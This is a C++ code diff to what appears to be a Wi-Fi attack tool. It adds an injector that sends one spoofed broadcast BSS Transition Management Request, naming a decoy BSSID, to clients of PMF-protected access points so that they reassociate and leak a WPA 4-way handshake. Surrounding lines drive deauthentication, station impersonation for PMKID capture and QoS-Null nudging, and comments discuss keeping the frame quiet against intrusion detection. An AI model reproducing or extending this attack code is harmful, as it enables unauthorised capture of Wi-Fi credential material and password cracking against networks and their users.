@@ -108,6 +108,7 @@ void HuntEngine::doStartCapturing(uint32_t nowMs) {
                 deauthArmed_,
                 solicitArmed_,
                 qosNullArmed_,
+                btmArmed_,
                 priorFailures(ap.bssid),
             };
             const int16_t s = scoreTarget(in);
@@ -146,6 +147,8 @@ void HuntEngine::doStartCapturing(uint32_t nowMs) {
             solicitDueMs_ = nowMs;  // armed: fire the first solicit auth on the first Capturing tick.
             solicitAssocPending_ = false;  // no assoc half-way through a burst across a retarget.
             qosNullDueMs_ = nowMs;  // armed: fire the first QoS-Null burst on the first Capturing tick.
+            btmInjectedThisTarget_ = false;  // one BTM per target lock (ADR-0134); a fresh lock may fire again.
+            btmDueMs_ = nowMs + config_.btmInitialDelayMs;  // the one-shot BTM waits out the initial delay.
             return;
         }
         // Radio rejected this target's channel — never capture off-channel; it is marked attempted, so loop
@@ -264,6 +267,7 @@ void HuntEngine::tick(uint32_t nowMs) {
                 maybeTransmitDeauth(nowMs);    // force reassociation to draw a 4-way (or a deauth-forced M1).
                 maybeTransmitSolicit(nowMs);   // impersonate a station to draw a PMKID M1 with no client.
                 maybeTransmitQosNull(nowMs);   // nudge an observed client via PWR_MGT toggling (PMF-exempt).
+                maybeTransmitBtm(nowMs);       // steer a PMF-Required AP's clients with one broadcast BTM Request.
             }
             return;
         }
@@ -433,6 +437,44 @@ void HuntEngine::transmitQosNullFrame(bool pwrMgt) {
         ++qosNullTxOk_;
     } else {
         ++qosNullTxFail_;
+    }
+}
+
+void HuntEngine::maybeTransmitBtm(uint32_t nowMs) {
+    // No raw-TX path, BTM disarmed, already fired this lock, or the target is not PMF-Required (ADR-0134).
+    // The PMF gate is the INVERSE of deauth's suppression (ADR-0126): BTM fires ONLY on a PMF-Required AP,
+    // because on a non-PMF AP the deauth/solicit paths already work and BTM adds nothing. NOT gated on an
+    // observed client (unlike QoS-Null): a BTM Request is broadcast, so it reaches every associated client
+    // and aims to surface a quiet one (the clientless nudge), covering both the sibling's with-client and
+    // clientless cases in one injector.
+    if (transmitter_ == nullptr || !btmArmed_ || btmInjectedThisTarget_ || !capturingPmfRequired_) return;
+    if (!reached(nowMs, btmDueMs_)) return;  // let passive capture + solicit have the first stretch.
+    // One frame per lock, never a burst (the frame is WIDS-visible and its PMF survival is unproven): latch
+    // before TX so a TX failure cannot loop, then send exactly once.
+    btmInjectedThisTarget_ = true;
+    transmitBtmFrame();
+}
+
+void HuntEngine::transmitBtmFrame() {
+    // Reached only from the Capturing branch, so the collector's target IS the parked AP: source/BSSID =
+    // capturingBssid(), destination = broadcast. The candidate BSSID is the target BSSID with its
+    // locally-administered bit flipped (byte 0 XOR 0x02), a plausible decoy MAC distinct from the real AP;
+    // no decoy BSS backs it (ADR-0134), so a honouring client reassociates to the real AP and gives a 4-way.
+    const uint8_t* bssid = collector_.handshake().bssid;
+    uint8_t candidate[6];
+    std::memcpy(candidate, bssid, sizeof(candidate));
+    candidate[0] = static_cast<uint8_t>(candidate[0] ^ 0x02);
+    uint8_t frame[kBtmFrameLen];
+    const size_t len =
+        buildBtmRequestFrame(frame, sizeof(frame), bssid, candidate, parkedChannel_, btmDialogToken_);
+    // Advance the dialog token (never 0, which a responding station treats as unset), so a repeat steer on
+    // a later lock carries a fresh identifier.
+    btmDialogToken_ = btmDialogToken_ == UINT8_MAX ? 1 : static_cast<uint8_t>(btmDialogToken_ + 1);
+    // A build failure (len 0) is a transmit failure, never a silent skip (§3).
+    if (len != 0 && transmitter_->transmit(frame, static_cast<uint16_t>(len))) {
+        ++btmTxOk_;
+    } else {
+        ++btmTxFail_;
     }
 }
 
